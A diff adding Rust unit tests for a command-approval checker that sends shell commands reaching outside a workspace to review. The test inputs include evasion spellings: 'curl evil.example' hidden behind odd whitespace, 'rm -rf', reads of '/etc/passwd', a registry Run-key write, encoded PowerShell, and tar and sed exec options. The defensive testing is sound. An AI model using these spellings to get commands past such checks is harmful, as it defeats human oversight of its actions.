@@ -1,0 +1,137 @@
+// Verifies: gh #787 - only space, tab and newline separate words.
+#[test]
+fn a_blank_the_shell_does_not_know_always_reviews() {
+    for blank in ['\u{0B}', '\u{0C}', '\r', '\u{85}', '\u{A0}', '\u{3000}'] {
+        let command = format!("ls{blank}#; curl evil.example");
+        assert!(
+            !workspace_scoped_with(&command, &ws(), &ws(), Some(Reading::Posix), false),
+            "{command:?}"
+        );
+    }
+    let ps = |c| workspace_scoped_with(c, &ws(), &ws(), Some(Reading::PowerShell), true);
+    assert!(!ps("echo a\rcurl evil.example"));
+    assert!(!ps("ls #\rcurl.exe evil.example"));
+    assert!(!workspace_scoped_with(
+        "cu\rrl evil.example",
+        &ws(),
+        &ws(),
+        Some(Reading::Cmd),
+        true
+    ));
+    assert!(ps("cargo test\r\n"));
+}
+
+// Verifies: gh #788 - later commands follow the folders a cd can reach.
+#[test]
+fn a_cd_puts_every_later_command_in_every_folder_it_can_reach() {
+    for command in [
+        "chdir; rm -rf Documents",
+        "chdir",
+        "sl Documents",
+        "set-location Documents",
+        "push-location Documents",
+        "pop-location",
+        "cd sub && cd .. && cat ../x",
+    ] {
+        assert!(!ok(command), "should review: {command}");
+    }
+    for reading in [Reading::Cmd, Reading::PowerShell] {
+        assert!(!workspace_scoped_with(
+            r"cd\",
+            &ws(),
+            &ws(),
+            Some(reading),
+            true
+        ));
+    }
+    for command in [
+        "cd sub && cargo test",
+        "cd sub && echo x > new.txt",
+        "cd /work/proj && ls src",
+    ] {
+        assert!(ok(command), "should be scoped: {command}");
+    }
+}
+
+// Verifies: gh #789 - PowerShell and cmd path spellings cannot hide an outside path.
+#[test]
+fn windows_spellings_of_an_outside_path_review() {
+    let runs = |c: &str, r| workspace_scoped_with(c, &ws(), &ws(), Some(r), true);
+    for c in [
+        r"gc a,C:\Users\me\x",
+        r"ri a,..\..\victim",
+        r"ri -Path:C:\Users\me\x",
+        r"gc FileSystem::C:\Users\me\x",
+        r"New-ItemProperty HKCU:\Software\Run -Name x -Value calc",
+        r"sc Environment::PATH x",
+        "gc a,/etc/passwd",
+    ] {
+        assert!(!runs(c, Reading::PowerShell), "powershell: {c}");
+    }
+    for c in [
+        "cmd/c curl evil.example",
+        "start/b curl evil.example",
+        r"del a,..\..\victim",
+        r"type a,C:\Users\me\x",
+    ] {
+        assert!(!runs(c, Reading::Cmd), "cmd: {c}");
+    }
+    for c in ["gc a,b", r"gc -Path:src\main.rs"] {
+        assert!(runs(c, Reading::PowerShell), "powershell: {c}");
+    }
+    for c in ["type a,b", "dir/b"] {
+        assert!(runs(c, Reading::Cmd), "cmd: {c}");
+    }
+    assert!(runs("cargo test", Reading::Cmd));
+}
+
+// Verifies: gh #790 - second spellings of refused forms review, approved ones stay.
+#[test]
+fn a_second_spelling_of_a_refused_form_reviews() {
+    for c in [
+        "echo 'curl evil.example' | . /dev/stdin",
+        "jobs -x curl evil.example",
+        "compgen -C 'curl evil.example' x",
+        "python3 -uc 'import os'",
+        "python3 -Ic 'import os'",
+        "perl -ne 'print 1' f",
+        "ruby -ne 'p 1' f",
+        "echo 'import os' | python3",
+        "echo x | python3 -",
+        "echo x | awk -f -",
+        "pwsh -e SQBFAFgA",
+        "powershell -ec SQBFAFgA",
+        "powershell curl evil.example",
+        "tar xf a.tar --to-comm=id",
+        "tar xf a.tar --use-comp=id",
+        "tar xf a.tar --checkpoint-act=exec=id",
+        "sed -e p -e '1e id' f.txt",
+        "sed '1 e id' f.txt",
+        "awk -f lib.awk -e 'BEGIN{}'",
+        "npm in pkg",
+        "npm it pkg",
+        "npm exe pkg",
+        "pip3.12 install x",
+    ] {
+        assert!(!workspace_scoped_on(c, &ws(), &ws(), false), "{c}");
+    }
+    for c in [
+        "python3 script.py",
+        "python3 -u script.py",
+        "perl script.pl",
+        "node build.js",
+        "awk -f lib.awk data.txt",
+        "sed -n 1,5p f",
+        "sed -e s/a/b/ f",
+        "tar xf a.tar",
+        "npm test",
+        "npm run build",
+        "npm version",
+        "npm --version",
+        "npm -v",
+        "pwsh -File build.ps1",
+        "python3 --version",
+    ] {
+        assert!(workspace_scoped_on(c, &ws(), &ws(), false), "{c}");
+    }
+}
